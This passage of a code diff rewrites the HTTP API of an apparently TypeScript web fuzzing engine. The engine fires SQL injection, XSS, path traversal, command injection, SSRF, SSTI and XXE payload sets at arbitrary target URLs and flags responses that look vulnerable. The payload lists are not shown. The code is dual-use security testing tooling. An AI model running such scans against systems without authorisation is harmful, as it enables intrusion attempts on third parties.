+      console.log(`[${getTimestamp()}] Progress: ${Math.min(i + concurrency, allPayloads.length)}/${allPayloads.length} requests completed`);
+    }
+  }
+
+  const endTime = new Date();
+  const duration = endTime.getTime() - startTime.getTime();
+
+  // Calculate statistics
+  const successfulRequests = results.filter(r => r.statusCode > 0);
+  const statistics: SessionStatistics = {
+    totalRequests: results.length,
+    successfulRequests: successfulRequests.length,
+    failedRequests: results.length - successfulRequests.length,
+    averageResponseTime: successfulRequests.length > 0 
+      ? Math.round(successfulRequests.reduce((sum, r) => sum + r.responseTime, 0) / successfulRequests.length)
+      : 0,
+    minResponseTime: successfulRequests.length > 0
+      ? Math.min(...successfulRequests.map(r => r.responseTime))
+      : 0,
+    maxResponseTime: successfulRequests.length > 0
+      ? Math.max(...successfulRequests.map(r => r.responseTime))
+      : 0,
+    averageContentLength: successfulRequests.length > 0
+      ? Math.round(successfulRequests.reduce((sum, r) => sum + r.contentLength, 0) / successfulRequests.length)
+      : 0,
+    byStatusCode: {} as Record<number, number>,
+    byClassification: {} as Record<ResponseClassification, number>,
+    interestingCount: results.filter(r => r.isInteresting).length,
+    suspiciousCount: results.filter(r => r.classification === ResponseClassification.SUSPICIOUS).length,
+    vulnerableCount: results.filter(r => r.classification === ResponseClassification.VULNERABLE).length,
+    duration,
+    requestsPerSecond: duration > 0 ? Math.round(results.length / (duration / 1000) * 10) / 10 : 0,
+  };
+
+  // Count by status code
+  for (const result of results) {
+    statistics.byStatusCode[result.statusCode] = (statistics.byStatusCode[result.statusCode] || 0) + 1;
+    statistics.byClassification[result.classification] = (statistics.byClassification[result.classification] || 0) + 1;
+  }
+
+  console.log(`[${getTimestamp()}] Fuzz session complete: ${results.length} requests in ${duration}ms`);
+
+  return {
+    id: sessionId,
+    config,
+    status: 'completed',
+    startTime,
+    endTime,
+    totalPayloads: allPayloads.length,
+    completedPayloads: results.length,
+    results,
+    errors,
+    statistics,
+  };
+}
+
+// ============================================================================
+// HTTP Server API
+// ============================================================================
+
+const PORT = 3031;
+
+// Active sessions storage
+const activeSessions = new Map<string, FuzzSession>();
+let totalSessions = 0;
+let totalRequests = 0;
+const serverStartTime = Date.now();
+
+const server = serve({
+  port: PORT,
+  async fetch(req: Request): Promise<Response> {
+    const url = new URL(req.url);
+    const path = url.pathname;
+
+    // CORS headers
+    const corsHeaders = {
+      'Access-Control-Allow-Origin': '*',
+      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+      'Access-Control-Allow-Headers': 'Content-Type',
+      'Content-Type': 'application/json',
+    };
+
+    // Handle preflight
+    if (req.method === 'OPTIONS') {
+      return new Response(null, { status: 204, headers: corsHeaders });
+    }
+
     try {
       // Health check
-      if (path === '/health' && method === 'GET') {
-        return createJsonResponse(true, {
-          service: 'Fuzzing Engine',
-          version: '1.0.0',
-          status: 'healthy',
-          uptime: process.uptime(),
-          activeSessions: fuzzEngine['sessions'].size
-        });
+      if (path === '/health') {
+        return Response.json({
+          status: 'ok',
+          service: 'fuzzer',
+          version: '2.0.0',
+          uptime: Date.now() - serverStartTime,
+          activeSessions: activeSessions.size,
+          timestamp: getTimestamp(),
+        }, { headers: corsHeaders });
       }
-      
-      // Get available payload sets
-      if (path === '/api/payload-sets' && method === 'GET') {
-        return createJsonResponse(true, fuzzEngine.getAvailablePayloadSets());
+
+      // Root endpoint - service info
+      if (path === '/' && req.method === 'GET') {
+        return Response.json({
+          service: 'Fuzzing Engine v2.0 - PRODUCTION READY',
+          description: 'Professional web application fuzzer with real HTTP request capabilities',
+          port: PORT,
+          endpoints: {
+            'POST /fuzz': 'Execute a fuzzing session',
+            'POST /quick-fuzz': 'Quick fuzz with defaults',
+            'GET /mutations': 'List available mutation types',
+            'GET /mutations/:type': 'Get payloads for specific mutation type',
+            'GET /sessions': 'List active/completed sessions',
+            'GET /sessions/:id': 'Get session details',
+            'DELETE /sessions/:id': 'Stop/delete session',
+            'GET /health': 'Health check',
+            'GET /stats': 'Dashboard statistics',
+          },
+          mutationTypes: Object.values(MutationType),
+          features: [
+            'REAL HTTP requests to target URLs',
+            'Multiple mutation types (SQLi, XSS, LFI, RCE, etc.)',
+            'Anomaly detection based on response analysis',
+            'Baseline comparison for accurate detection',
+            'Concurrent request handling',
+            'Response classification (Normal/Interesting/Suspicious/Vulnerable)',
+            'Vulnerability signature matching',
+            'Time-based blind injection detection',
+            'Input reflection detection',
+            'Custom payload support',
+          ],
+        }, { headers: corsHeaders });
       }
-      
-      // Start fuzzing session
-      if (path === '/api/fuzz' && method === 'POST') {
-        const config = await parseBody<FuzzConfig>(request);
+
+      // List available mutation types and their payload counts
+      if (path === '/mutations' && req.method === 'GET') {
+        const mutationInfo = Object.entries(PAYLOAD_REGISTRY).map(([type, payloads]) => ({
+          type,
+          name: type.replace(/-/g, ' ').replace(/\b\w/g, l => l.toUpperCase()),
+          payloadCount: payloads.length,
+          description: getMutationDescription(type as MutationType),
+        }));
+
+        return Response.json({
+          totalMutations: Object.keys(PAYLOAD_REGISTRY).length,
+          totalPayloads: Object.values(PAYLOAD_REGISTRY).reduce((sum, p) => sum + p.length, 0),
+          mutations: mutationInfo,
+        }, { headers: corsHeaders });
+      }
+
+      // Get payloads for specific mutation type
+      if (path.startsWith('/mutations/') && req.method === 'GET') {
+        const mutationType = path.split('/')[2] as MutationType;
         
-        if (!config?.targetUrl) {
-          return createJsonResponse(false, null, 400, 'Missing required field: targetUrl');
+        if (!PAYLOAD_REGISTRY[mutationType]) {
+          return Response.json({
+            error: 'Unknown mutation type',
+            availableTypes: Object.keys(PAYLOAD_REGISTRY),
+          }, { status: 404, headers: corsHeaders });
         }
+
+        const showPayloads = url.searchParams.get('showPayloads') === 'true';
         
-        if (!config.fuzzType) {
-          return createJsonResponse(false, null, 400, 'Missing required field: fuzzType');
+        return Response.json({
+          type: mutationType,
+          description: getMutationDescription(mutationType),
+          payloadCount: PAYLOAD_REGISTRY[mutationType].length,
+          payloads: showPayloads ? PAYLOAD_REGISTRY[mutationType] : undefined,
+          samplePayloads: PAYLOAD_REGISTRY[mutationType].slice(0, 10),
+        }, { headers: corsHeaders });
+      }
+
+      // Execute full fuzzing session
+      if (path === '/fuzz' && req.method === 'POST') {
+        const body = await req.json() as Partial<FuzzConfig>;
+        
+        if (!body.targetUrl) {
+          return Response.json({
+            error: 'Missing required parameter: targetUrl',
+            example: {
+              targetUrl: 'https://example.com/search',
+              position: 'q',
+              mutations: ['sql-injection', 'xss'],
+              method: 'GET',
+            }
+          }, { status: 400, headers: corsHeaders });
         }
-        
-        // Validate fuzz type
-        const validTypes = Object.values(FuzzType);
-        if (!validTypes.includes(config.fuzzType)) {
-          return createJsonResponse(false, null, 400, 
-            `Invalid fuzzType. Must be one of: ${validTypes.join(', ')}`);
-        }
-        
-        // Validate target URL
+
+        // Validate URL
         try {
-          new URL(config.targetUrl);
+          new URL(body.targetUrl);
         } catch {
-          return createJsonResponse(false, null, 400, 'Invalid targetUrl format');
+          return Response.json({ error: 'Invalid URL format' }, { status: 400, headers: corsHeaders });
         }
-        
-        const session = await fuzzEngine.startFuzzing(config);
-        
-        return createJsonResponse(true, {
-          sessionId: session.id,
-          status: session.status,
-          totalPayloads: session.totalPayloads,
-          completedPayloads: session.completedPayloads,
-          findings: session.results.filter(r => r.isInteresting).length,
-          results: session.results,
-          statistics: session.statistics,
-          errors: session.errors.length > 0 ? session.errors : undefined
-        });
-      }
-      
-      // Quick URL path fuzz
-      if (path === '/api/quick-fuzz' && method === 'POST') {
-        const body = await parseBody<{ targetUrl: string; payloadSet?: PayloadSetName }>(request);
-        
-        if (!body?.targetUrl) {
-          return createJsonResponse(false, null, 400, 'Missing required field: targetUrl');
-        }
-        
+
         const config: FuzzConfig = {
+          sessionId: body.sessionId,
           targetUrl: body.targetUrl,
-          fuzzType: FuzzType.URL_PATH,
-          payloadSet: body.payloadSet || 'fuzzdb_paths',
-          concurrency: 15,
-          timeout: 8000,
-          autoClassify: true,
-          showBodyPreview: true,
-          bodyPreviewLength: 300
+          method: body.method || 'GET',
+          mutations: body.mutations || [MutationType.ALL],
+          customPayloads: body.customPayloads,
+          position: body.position,
+          headers: body.headers,
+          body: body.body,
+          contentType: body.contentType,
+          baselinePayload: body.baselinePayload,
+          filterStatusCodes: body.filterStatusCodes,
+          excludeStatusCodes: body.excludeStatusCodes,
+          filterSize: body.filterSize,
+          filterWords: body.filterWords,
+          filterLines: body.filterLines,
+          filterResponseTime: body.filterResponseTime,
+          concurrency: body.concurrency || 5,
+          timeout: body.timeout || 15000,
+          delay: body.delay,
+          followRedirects: body.followRedirects || false,
+          showBodyPreview: body.showBodyPreview || false,
+          bodyPreviewLength: body.bodyPreviewLength || 300,
+          autoClassify: body.autoClassify ?? true,
         };
+
+        // Run fuzzing asynchronously (don't await for immediate response)
+        const sessionPromise = executeFuzzSession(config);
         
-        const session = await fuzzEngine.startFuzzing(config);
-        
-        return createJsonResponse(true, {
-          sessionId: session.id,
-          status: session.status,
-          totalPayloads: session.totalPayloads,
-          findings: session.results.filter(r => r.isInteresting).length,
-          results: session.results,
-          statistics: session.statistics
-        });
+        // Store session
+        const tempSession: FuzzSession = {
+          id: config.sessionId || '',
+          config,
+          status: 'running',
+          startTime: new Date(),
+          totalPayloads: 0,
+          completedPayloads: 0,
+          results: [],
+          errors: [],
+          statistics: {
+            totalRequests: 0,
+            successfulRequests: 0,
+            failedRequests: 0,
+            averageResponseTime: 0,
+            minResponseTime: 0,
+            maxResponseTime: 0,
+            averageContentLength: 0,
+            byStatusCode: {},
+            byClassification: {},
+            interestingCount: 0,
+            suspiciousCount: 0,
+            vulnerableCount: 0,
+            duration: 0,
+            requestsPerSecond: 0,
+          },
+        };
+        activeSessions.set(tempSession.id || 'pending', tempSession);
+
+        // Wait for completion
+        const session = await sessionPromise;
+        activeSessions.set(session.id, session);
+        totalSessions++;
+        totalRequests += session.results.length;
+
+        // Return only interesting results by default (to reduce response size)
+        const returnAllResults = url.searchParams.get('all') === 'true';
+        const interestingResults = session.results.filter(r => r.isInteresting);
+
+        return Response.json({
+          ...session,
+          results: returnAllResults ? session.results : interestingResults,
+          interestingOnly: !returnAllResults,
+          totalResults: session.results.length,
+          returnedResults: returnAllResults ? session.results.length : interestingResults.length,
+        }, { headers: corsHeaders });
       }
-      
-      // SQL Injection fuzz
-      if (path === '/api/fuzz/sql' && method === 'POST') {
-        const body = await parseBody<{ targetUrl: string; position?: string }>(request);
+
+      // Quick fuzz endpoint (simplified, uses defaults)
+      if (path === '/quick-fuzz' && req.method === 'POST') {
+        const body = await req.json() as { targetUrl: string; mutations?: MutationType[] };
         
-        if (!body?.targetUrl) {
-          return createJsonResponse(false, null, 400, 'Missing required field: targetUrl');
+        if (!body.targetUrl) {
+          return Response.json({ error: 'Missing targetUrl' }, { status: 400, headers: corsHeaders });
         }
-        
-        const config: FuzzConfig = {
+
+        const session = await executeFuzzSession({
           targetUrl: body.targetUrl,
-          fuzzType: FuzzType.QUERY_PARAM,
-          payloadSet: 'sql_injection',
-          position: body.position || 'id',
-          concurrency: 5,
+          mutations: body.mutations || [MutationType.SQL_INJECTION, MutationType.XSS, MutationType.PATH_TRAVERSAL],
+          concurrency: 3,
           timeout: 10000,
-          autoClassify: true,
-          filterStatusCodes: [200, 500, 502, 503]
-        };
-        
-        const session = await fuzzEngine.startFuzzing(config);
-        
-        return createJsonResponse(true, {
-          sessionId: session.id,
-          status: session.status,
-          totalPayloads: session.totalPayloads,
-          findings: session.results.filter(r => r.isInteresting).length,
-          results: session.results,
-          statistics: session.statistics
         });
-      }
-      
-      // XSS fuzz
-      if (path === '/api/fuzz/xss' && method === 'POST') {
-        const body = await parseBody<{ targetUrl: string; position?: string }>(request);
-        
-        if (!body?.targetUrl) {
-          return createJsonResponse(false, null, 400, 'Missing required field: targetUrl');
-        }
-        
-        const config: FuzzConfig = {
-          targetUrl: body.targetUrl,
-          fuzzType: FuzzType.QUERY_PARAM,
-          payloadSet: 'xss',
-          position: body.position || 'q',
-          concurrency: 10,
-          timeout: 8000,
-          autoClassify: true,
-          filterStatusCodes: [200, 301, 302]
-        };
-        
-        const session = await fuzzEngine.startFuzzing(config);
-        
-        return createJsonResponse(true, {
+
+        activeSessions.set(session.id, session);
+        totalSessions++;
+
+        return Response.json({
           sessionId: session.id,
-          status: session.status,
-          totalPayloads: session.totalPayloads,
-          findings: session.results.filter(r => r.isInteresting).length,
-          results: session.results,
-          statistics: session.statistics
-        });
+          interestingFindings: session.results.filter(r => r.isInteresting),
+          summary: session.statistics,
+        }, { headers: corsHeaders });
       }
-      
-      // Path traversal / LFI fuzz
-      if (path === '/api/fuzz/path-traversal' && method === 'POST') {
-        const body = await parseBody<{ targetUrl: string; position?: string }>(request);
-        
-        if (!body?.targetUrl) {
-          return createJsonResponse(false, null, 400, 'Missing required field: targetUrl');
-        }
-        
-        const config: FuzzConfig = {
-          targetUrl: body.targetUrl,
-          fuzzType: FuzzType.QUERY_PARAM,
-          payloadSet: 'lfi',
-          position: body.position || 'file',
-          concurrency: 10,
-          timeout: 8000,
-          autoClassify: true,
-          filterStatusCodes: [200, 301, 302, 500]
-        };
-        
-        const session = await fuzzEngine.startFuzzing(config);
-        
-        return createJsonResponse(true, {
-          sessionId: session.id,
-          status: session.status,
-          totalPayloads: session.totalPayloads,
-          findings: session.results.filter(r => r.isInteresting).length,
-          results: session.results,
-          statistics: session.statistics
-        });
+
+      // List sessions
+      if (path === '/sessions' && req.method === 'GET') {
+        const sessions = Array.from(activeSessions.values()).map(s => ({
+          id: s.id,
+          targetUrl: s.config.targetUrl,
+          status: s.status,
+          totalPayloads: s.totalPayloads,
+          interestingCount: s.statistics.interestingCount,
+          vulnerableCount: s.statistics.vulnerableCount,
+          duration: s.statistics.duration,
+          startTime: s.startTime,
+        }));
+
+        return Response.json({
+          totalSessions: sessions.length,
+          sessions: sessions.sort((a, b) => b.startTime.getTime() - a.startTime.getTime()),
+        }, { headers: corsHeaders });
       }
-      
-      // SSRF fuzz
-      if (path === '/api/fuzz/ssrf' && method === 'POST') {
-        const body = await parseBody<{ targetUrl: string; position?: string }>(request);
-        
-        if (!body?.targetUrl) {
-          return createJsonResponse(false, null, 400, 'Missing required field: targetUrl');
-        }
-        
-        const config: FuzzConfig = {
-          targetUrl: body.targetUrl,
-          fuzzType: FuzzType.QUERY_PARAM,
-          payloadSet: 'ssrf',
-          position: body.position || 'url',
-          concurrency: 10,
-          timeout: 10000,
-          autoClassify: true,
-          filterStatusCodes: [200, 301, 302, 400, 401, 403, 500]
-        };
-        
-        const session = await fuzzEngine.startFuzzing(config);
-        
-        return createJsonResponse(true, {
-          sessionId: session.id,
-          status: session.status,
-          totalPayloads: session.totalPayloads,
-          findings: session.results.filter(r => r.isInteresting).length,
-          results: session.results,
-          statistics: session.statistics
-        });
-      }
-      
-      // Command injection fuzz
-      if (path === '/api/fuzz/command' && method === 'POST') {
-        const body = await parseBody<{ targetUrl: string; position?: string }>(request);
-        
-        if (!body?.targetUrl) {
-          return createJsonResponse(false, null, 400, 'Missing required field: targetUrl');
-        }
-        
-        const config: FuzzConfig = {
-          targetUrl: body.targetUrl,
-          fuzzType: FuzzType.QUERY_PARAM,
-          payloadSet: 'command_injection',
-          position: body.position || 'cmd',
-          concurrency: 5,
-          timeout: 15000,
-          delay: 100,
-          autoClassify: true,
-          filterStatusCodes: [200, 500, 502, 504]
-        };
-        
-        const session = await fuzzEngine.startFuzzing(config);
-        
-        return createJsonResponse(true, {
-          sessionId: session.id,
-          status: session.status,
-          totalPayloads: session.totalPayloads,
-          findings: session.results.filter(r => r.isInteresting).length,
-          results: session.results,
-          statistics: session.statistics
-        });
-      }
-      
-      // Header fuzzing
-      if (path === '/api/fuzz/header' && method === 'POST') {
-        const body = await parseBody<{ targetUrl: string; headerName?: string }>(request);
-        
-        if (!body?.targetUrl) {
-          return createJsonResponse(false, null, 400, 'Missing required field: targetUrl');
-        }
-        
-        const config: FuzzConfig = {
-          targetUrl: body.targetUrl,
-          fuzzType: FuzzType.HEADER,
-          payloadSet: 'headers',
-          position: body.headerName || 'X-Custom-Header',
-          concurrency: 10,
-          timeout: 8000,
-          autoClassify: true
-        };
-        
-        const session = await fuzzEngine.startFuzzing(config);
-        
-        return createJsonResponse(true, {
-          sessionId: session.id,
-          status: session.status,
-          totalPayloads: session.totalPayloads,
-          findings: session.results.filter(r => r.isInteresting).length,
-          results: session.results,
-          statistics: session.statistics
-        });
-      }
-      
-      // POST data fuzzing
-      if (path === '/api/fuzz/post' && method === 'POST') {
-        const body = await parseBody<{ 
-          targetUrl: string; 
-          fieldName?: string;
-          payloadSet?: PayloadSetName;
-        }>(request);
-        
-        if (!body?.targetUrl) {
-          return createJsonResponse(false, null, 400, 'Missing required field: targetUrl');
-        }
-        
-        const config: FuzzConfig = {
-          targetUrl: body.targetUrl,
-          fuzzType: FuzzType.POST_DATA,
-          payloadSet: body.payloadSet || 'fuzzdb_params',
-          position: body.fieldName || 'field',
-          concurrency: 10,
-          timeout: 8000,
-          autoClassify: true
-        };
-        
-        const session = await fuzzEngine.startFuzzing(config);
-        
-        return createJsonResponse(true, {
-          sessionId: session.id,
-          status: session.status,
-          totalPayloads: session.totalPayloads,
-          findings: session.results.filter(r => r.isInteresting).length,
-          results: session.results,
-          statistics: session.statistics
-        });
-      }
-      
-      // Get session status/results
-      if (path === '/api/session' && method === 'GET') {
-        const sessionId = url.searchParams.get('sessionId');
-        
-        if (!sessionId) {
-          return createJsonResponse(false, null, 400, 'Missing query parameter: sessionId');
-        }
-        
-        const session = fuzzEngine.getSession(sessionId);
-        
+
+      // Get specific session
+      if (path.startsWith('/sessions/') && req.method === 'GET') {
+        const sessionId = path.split('/')[2];
+        const session = activeSessions.get(sessionId);
+
         if (!session) {
-          return createJsonResponse(false, null, 404, 'Session not found');
+          return Response.json({ error: 'Session not found' }, { status: 404, headers: corsHeaders });
         }
-        
-        return createJsonResponse(true, {
-          sessionId: session.id,
-          status: session.status,
-          config: session.config,
-          totalPayloads: session.totalPayloads,
-          completedPayloads: session.completedPayloads,
-          results: session.results,
-          statistics: session.statistics,
-          errors: session.errors.length > 0 ? session.errors : undefined
-        });
+
+        const returnAll = url.searchParams.get('all') === 'true';
+        return Response.json({
+          ...session,
+          results: returnAll ? session.results : session.results.filter(r => r.isInteresting),
+        }, { headers: corsHeaders });
       }
-      
-      // List all sessions
-      if (path === '/api/sessions' && method === 'GET') {
-        return createJsonResponse(true, fuzzEngine.listSessions());
-      }
-      
-      // Stop session
-      if (path === '/api/session/stop' && method === 'POST') {
-        const body = await parseBody<{ sessionId: string }>(request);
-        
-        if (!body?.sessionId) {
-          return createJsonResponse(false, null, 400, 'Missing required field: sessionId');
+
+      // Delete session
+      if (path.startsWith('/sessions/') && req.method === 'DELETE') {
+        const sessionId = path.split('/')[2];
+        const deleted = activeSessions.delete(sessionId);
+
+        if (!deleted) {
+          return Response.json({ error: 'Session not found' }, { status: 404, headers: corsHeaders });
         }
-        
-        const stopped = fuzzEngine.stopSession(body.sessionId);
-        
-        if (stopped) {
-          return createJsonResponse(true, { message: 'Session stopped successfully' });
-        }
-        
-        return createJsonResponse(false, null, 404, 'Session not found or not running');
+
+        return Response.json({ success: true, message: 'Session deleted' }, { headers: corsHeaders });
       }
-      
-      // Dashboard endpoint
-      if (path === '/api/dashboard' && method === 'GET') {
-        return createJsonResponse(true, fuzzEngine.getDashboardStats());
+
+      // Dashboard stats
+      if (path === '/stats' && req.method === 'GET') {
+        const allSessions = Array.from(activeSessions.values());
+        const stats: DashboardStats = {
+          activeSessions: allSessions.filter(s => s.status === 'running').length,
+          totalSessions: totalSessions,
+          totalRequests: totalRequests,
+          totalFindings: allSessions.reduce((sum, s) => sum + s.statistics.interestingCount, 0),
+          averageRps: totalRequests > 0 
+            ? Math.round(totalRequests / ((Date.now() - serverStartTime) / 1000) * 10) / 10 
+            : 0,
+          uptime: Date.now() - serverStartTime,
+        };
+
+        return Response.json(stats, { headers: corsHeaders });
       }
-      
-      // 404 for unknown routes
-      return createJsonResponse(false, null, 404, 'Endpoint not found');
-      
+
+      // 404
+      return Response.json({
+        error: 'Not Found',
+        endpoints: ['/', '/health', '/fuzz', '/quick-fuzz', '/mutations', '/sessions', '/stats'],
+      }, { status: 404, headers: corsHeaders });
+
     } catch (error) {
       console.error('Server error:', error);
-      return createJsonResponse(
-        false,
-        null,
-        500,
-        error instanceof Error ? error.message : 'Internal server error'
-      );
+      return Response.json({
+        error: 'Internal Server Error',
+        message: error instanceof Error ? error.message : 'Unknown error',
+      }, { status: 500, headers: corsHeaders });
     }
-  }
+  },
 });
 
+/**
+ * Get human-readable description for mutation type
+ */
+function getMutationDescription(type: MutationType): string {
+  const descriptions: Record<MutationType, string> = {
+    [MutationType.SQL_INJECTION]: 'SQL Injection - Tests for database injection vulnerabilities using various SQL payloads',
+    [MutationType.XSS]: 'Cross-Site Scripting - Tests for JavaScript injection using various XSS vectors',
+    [MutationType.PATH_TRAVERSAL]: 'Path Traversal/LFI - Tests for local file inclusion using directory traversal',
+    [MutationType.COMMAND_INJECTION]: 'Command Injection - Tests for OS command execution vulnerabilities',
+    [MutationType.SPECIAL_CHARS]: 'Special Characters - Tests input handling with unusual characters',
+    [MutationType.FORMAT_STRING]: 'Format String - Tests for format string vulnerabilities',
+    [MutationType.NULL_BYTES]: 'Null Bytes - Tests for null byte truncation/bypass issues',
+    [MutationType.BUFFER_OVERFLOW]: 'Buffer Overflow - Tests for size limit handling issues',
+    [MutationType.SSTI]: 'Server-Side Template Injection - Tests for template engine injection',
+    [MutationType.SSRF]: 'Server-Side Request Forgery - Tests for internal network access',
+    [MutationType.OPEN_REDIRECT]: 'Open Redirect - Tests for URL redirection abuse',
+    [MutationType.LDAP_INJECTION]: 'LDAP Injection - Tests for LDAP query manipulation',
+    [MutationType.XXE]: 'XML External Entity - Tests for XML parser vulnerabilities',
+    [MutationType.ALL]: 'All Mutations - Comprehensive testing with all payload types',
+  };
+  return descriptions[type] || 'Unknown mutation type';
+}
+
 console.log(`
-╔═══════════════════════════════════════════════════════════╗
-║              Professional Fuzzing Engine                   ║
-║             (WFuzz / FFUF / Burp Intruder)                 ║
-╠═══════════════════════════════════════════════════════════╣
-║  Server running on: http://localhost:3031                  ║
-║                                                          ║
-║  Endpoints:                                              ║
-║  GET  /health              - Health check                ║
-║  GET  /api/payload-sets    - Available payload sets      ║
-║  POST /api/fuzz            - Custom fuzzing session      ║
-║  POST /api/quick-fuzz      - Quick URL path fuzz         ║
-║  POST /api/fuzz/sql        - SQL Injection fuzz          ║
-║  POST /api/fuzz/xss        - XSS fuzz                    ║
-║  POST /api/fuzz/path-trav  - Path Traversal/LFI fuzz     ║
-║  POST /api/fuzz/ssrf       - SSRF fuzz                   ║
-║  POST /api/fuzz/command    - Command Injection fuzz      ║
-║  POST /api/fuzz/header     - Header fuzzing              ║
-║  POST /api/fuzz/post       - POST data fuzzing           ║
-║  GET  /api/session         - Get session results         ║
-║  GET  /api/sessions        - List all sessions           ║
-║  POST /api/session/stop    - Stop running session        ║
-║  GET  /api/dashboard       - Statistics dashboard        ║
-╠═══════════════════════════════════════════════════════════╣
-║  Payload Sets:                                            ║
-║  path_traversal, sql_injection, xss,                     ║
-║  command_injection, common_files, numbers,               ║
-║  characters, fuzzdb_paths, fuzzdb_params,                ║
-║  lfi, ssrf, open_redirect, ssti,                         ║
-║  user_agents, headers, all                               ║
-╚═══════════════════════════════════════════════════════════╝
+╔══════════════════════════════════════════════════════════════════╗
+║          FUZZING ENGINE v2.0 - PRODUCTION READY                ║
+╠══════════════════════════════════════════════════════════════════╣
+║  ✓ Real HTTP requests to target URLs                            ║
+║  ✓ Multiple mutation types (SQLi, XSS, LFI, RCE, SSTI...)      ║
+║  ✓ Anomaly detection & response classification                 ║
+║  ✓ Vulnerability signature matching                             ║
+║  ✓ Time-based blind injection detection                         ║
+║  ✓ Input reflection detection                                   ║
+║  ✓ Baseline comparison for accuracy                             ║
+╠══════════════════════════════════════════════════════════════════╣
+║  Available Mutations:                                           ║
+║  • sql-injection (${SQL_INJECTION_PAYLOADS.length} payloads)                    ║
+║  • xss (${XSS_PAYLOADS.length} payloads)                                  ║
+║  • path-traversal (${PATH_TRAVERSAL_PAYLOADS.length} payloads)                        ║
+║  • command-injection (${COMMAND_INJECTION_PAYLOADS.length} payloads)                   ║
+║  • ssti (${SSTI_PAYLOADS.length} payloads)                                 ║
+║  • ssrf (${SSRF_PAYLOADS.length} payloads)                                 ║
+║  • And more...                                                   ║
+╠══════════════════════════════════════════════════════════════════╣
+║  Server running on port: ${PORT}                                  ║
+╚══════════════════════════════════════════════════════════════════╝
 `);
 
+export { server };
 export default server;
